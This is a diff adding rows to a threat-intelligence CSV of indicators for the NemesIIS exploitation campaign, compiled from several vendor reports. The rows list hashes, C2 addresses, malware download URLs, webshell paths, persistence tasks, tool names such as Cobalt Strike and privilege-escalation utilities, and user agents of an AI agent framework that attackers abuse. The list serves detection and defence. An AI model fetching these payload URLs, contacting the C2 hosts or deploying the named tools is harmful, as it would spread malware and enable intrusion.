+ip_port,149.56.17.168:8384,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+ip_port,180.71.194.241:4999,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+ip_port,180.71.194.241:5999,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+ip_port,193.239.166.54:81,C2 used by 65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+ip_port,38.242.137.130:7000,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+ip_port,59.96.60.100:6767,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0,recovery-stage.ps1,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96,Administrator_svc.ps1,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb,"batch script ""f""",https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257,hosted on kaquanhao.oss-cn-hongkong.aliyuncs.com,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,nms_stage.exe,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,802d0178d4577b71094561bf590cb682c0fb4fcb8d5797e6ad4c2ade4f23edb9,1.ps1 from 45.86.68[.]64,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9,EfsRuntime.cs.gz,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,90a17fd47fe1042cd86ae32fba8d9a5ccdef6162578d9c384fe534112700fb64,Invoke-ConPtyShell.ps1 from github/antonioCoco,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd,"""x"" script (downloads nw.exe)",https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820,ancient aspx webshell,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28,godpotato-net4.exe,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,9b37d451a5ff56a337a5398713326e98b07f70c672e3a1fd642dfc68a016d97b,agent-windows-stable Rust miner dropper,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,a50d9954c0a50e5804065a8165b18571048160200249766bfa2f75d03c8cb6d0,svchost malware,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,f004643fe2538eae4051661e0a567498d46c81c934bf0e0a8ea2ed454e39cc41,nw.exe,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,ftp://194.36.178.241/upsupx3.txt,C2 used by 65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://134.255.225.217:8082/get/uicaNWXeUJ/netsrv.exe,30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://149.56.17.168:8384/t/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/Administrator_svc.ps1,1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96A,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://149.56.17.168:8384/t/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/EfsRuntime.cs.gz?v=904f2ba6d5a4d7d1,904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://149.56.17.168:8384/t/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/recovery-stage.ps1,1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://149.56.17.168:8384/u/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/Administrator_svc-result.json,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://149.56.17.168:8384/u/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/recovery-stage.err,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://149.56.17.168:8384/u/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/recovery-stage.ok,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://193.239.166.54:81/ip,C2 used by 65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://193.239.166.54:81/report,C2 used by 65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://193.239.166.54:81/report.php,C2 used by 65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,http://193.239.166.54:81/upsupx3.txt,C2 used by 65fd3e98119cdbbc9d47e6c521e35f3f382fadad31a3053bc019bdbf57ad687a,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,https://pub-9156483da38d45109355f96a7ae12cc1.r2.dev/agent-windows.exe,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,https://pub-9156483da38d45109355f96a7ae12cc1.r2.dev/agent-windows-stable,,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+url,https://un.info.np/users/app_protected_files/af8edbbd-f352-4266-b02d-8c58c5c2206b/profile/20261294730111.aspx,aspx webshell,https://github.com/huntresslabs/threat-intel/raw/main/2026/2026-12/20261210_IoC_NemesIIS.csv
+sha256,ce86b976ff582588a6f1e87b7f12c250b8952bb1954309a252cb1c1f0dc41d3b,"Miner (Sophos Incident 1, Weaxor chain)",https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+sha256,651c19579d6448c72974c71e595fd5053e633a4fbd2cf03d8f6eb1814c51cc08,.sorry payload.dat (Sophos Incident 2),https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+sha1,93b2fbc10a13f1ae7f7d2a7fca187e70ccf5724d,".sorry FileEncryptor20.dll, Troj/Ransom-HMV",https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+ip_port,192.163.172.224:36351,Injected-notepad stager C2 before Weaxor (Incident 1),https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+ip,193.143.1.163,Weaxor encryptor C2 (Incident 1),https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+ip_port,180.71.194.241:1999,"Batch-file downloader, miner cluster seen on 574+ servers (Incident 2)",https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+ip,198.211.104.54,.sorry payload beacon / payload host,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_path,"C:\ProgramData\DeviceHealth_<10 hex>\{project.xml,payload.dat,task.xml}",.sorry MSBuild loader,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_path,C:\ProgramData\DeviceHealth_marker_<10 hex>.txt,.sorry loader marker,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+scheduled_task,\Microsoft\Windows\DeviceHealth\D<10 hex>,.sorry SYSTEM task launching MSBuild,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+scheduled_task,\MicrosoftEdgeUpdateTask<4 hex>,Miner persistence (Incident 1),https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_path,C:\Windows\System32\svchost.<5 chars>.exe,Weaxor encryptor drop,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_path,C:\bootmgr.rox,Weaxor encrypted boot manager,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_name,RECOVERY INFORMATION.txt / rox.txt,Weaxor ransom notes,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_ext,.rox,Weaxor encrypted-file extension,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+file_ext,.sorry (.tmpab/.tmpac intermediates),.sorry ransomware,https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware
+url,http://198.211.104.54/data.js,Sorry loader payload fetched in memory,https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader
+ip,143.198.171.155,"Same loader kit, payload hello.png",https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader
+ip,168.144.137.247,Exploit source that infected public Exchange trap with Sorry,https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader
+user_agent,nemesiis-cve-2026-142748-poc,Exploit harness UA inherited from public PoC,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+http_response_header,X-NemesIIS,Set by successful injection (8 hex chars),https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+string,NEMESIIS-R / NEMESIIS-EXEC / NEMESIIS-FILE,Response body markers,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+file_name,g<10 hex>.aspx ; *.q7x,Hidden web shell in web folder (~1.5 KB),https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,32265dba6092b3a07215cf747b4b74b5102c71121dbc517b536d1c8a2dc6e067,d.exe loader,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,1db82169abee385db44f332d5307ddc63a2f00dcc7cd6faeedfc9165daa0e93e,earlier loader build,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,2aaa6cc9984ccb8c67847a985a37d8f76ddb5d77591fe21e94350296bac10519,payload inside loaders,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,5291c6505d50e3d5797084929f250adddcc36f926bbe1bcf56af46c3bdae513c,mrsx.exe SYSTEM command runner,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,ff8e50436785427fef9aff7c348a7293cbc820a13714d901e057bd7398b555af,tdrv2.exe test program,https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d,PrintSpoofer64 (ps64.exe/svc64.exe),https://infrawatch.com/blog/artex-us-government-servers-nemesiis
+sha256,86c594cadd28bae02a1e24e70b1de54e0858cd0cdc6f54047fba80a5924ed60b,EfsPotato.exe,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,be02ad3f4d5a213a1e081ed5760cc0f062dc1cd60d259c45cde1b02f3d934bf4,psp2.bin PrintSpoofer .NET port,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,e899643cefefa49c8f330231789a5372e4a0df767f4d080d00b6fdbe2df5a85f,PrintSpoofer build,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,95b115038debcff42c6fe6cf1a89e4072b3e03f360ef62460cffcf7f5f4bdda7,pnp46.exe PrintNotifyPotato,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,162e733b7faacddeb01319ad7a35c05aca5954a2832e1b23aad39ec49f6138b2,PNP360 DLL,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,00f186ee65275a66cd079f4e887f557bedee2898cc7efc5840c62f7bd077557c,CoercedPotato,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,feddb10673b1a06b53de61fd871c66f13b199244ad3a58686a4d834674837838,payload.ps1 webshell dropper,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,b6d9d835f6ea5310e6c4d6766cead7645f87d07ea65050ac0e2ba9f5817321e7,poc_v3.py operator exploit variant,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+sha256,2b7b145985ecffb2c57b965d5fb3efc2fa5f96f2246bdd6226921cf132812117,nemesiis.py public exploit tool,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+file_path,C:\ProgramData\svcd\svcd.exe,Operator artifact (SOCRadar),https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+file_path,C:\ProgramData\svcnet.exe,Operator artifact (SOCRadar),https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+file_path,C:\inetpub\wwwroot\z213807ede9.aspx,Operator artifact (SOCRadar),https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+scheduled_task,\Microsoft\Network\svcn,Relaunches chisel client every 15 min,https://socradar.io/blog/us-government-exploitation-nemesiis-cve-2026-142748/
+ip,67.220.72.79,Exploit source IP (Rapid7),https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+ip,91.224.92.155,Exploit source IP (Rapid7),https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+ip,211.167.49.15,Exploit source IP (Rapid7),https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+ip,104.248.167.239,Exploit source IP (Rapid7),https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+ip,64.227.29.56,Exploit source IP (Rapid7),https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+ip_port,38.33.137.165:21053,Cobalt Strike 4.4 beacon C2 (Rapid7),https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+uri,/Swagger/Display/ver2/v9.26/cloud/2A8GE,Cobalt Strike GET URI,https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+uri,/Swagger/Define/ver2/v4.01/cloud/XLNZ7,Cobalt Strike POST URI,https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+user_agent,Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6,Cobalt Strike beacon UA,https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+ip,186.190.215.154,Sent request that executed whoami (GTHost AS63023),https://www.securityhq.com/adversary-labs/nemesiis-exploited-in-the-wild-analysis-of-an-iis-compromise/
+ip,45.136.184.135,Earlier exploit requests,https://www.securityhq.com/adversary-labs/nemesiis-exploited-in-the-wild-analysis-of-an-iis-compromise/
+user_agent,artex-enrich/*,ARTEX asset-enrichment requests,https://www.microsoft.com/en-us/security/blog/2026/11/25/what-defenders-need-to-know-artex-agentic-ai-framework-threat-actors-abuse/
+user_agent,norma/*,ARTEX agent web-fetch tool,https://www.microsoft.com/en-us/security/blog/2026/11/25/what-defenders-need-to-know-artex-agentic-ai-framework-threat-actors-abuse/
+domain,www.ll0c.top,DSHBackdoor C2 (port 24819),https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+domain,yk.bjgdgn.com,DSHBackdoor C2 (port 24819),https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+domain,24357.6skw.com,DSHBackdoor fallback C2,https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+domain,888317.xyz,TDGate primary C2,https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+domain,123872.xyz,TDGate C2 variant,https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+string,Global\TdAgentSingleInstance,TDGate mutex,https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+email,datahelper@cyberfear.com,Weaxor ransom contact,https://www.threatray.com/blog/inside-the-malware-deployed-through-nemesiis
+ip,198.211.104.54,"Sorry ransomware loader source/payload host (data.js); seen on Lupovis sensors 11 Dec 22:18 UTC; same IP Sophos lists for .sorry C2",https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader
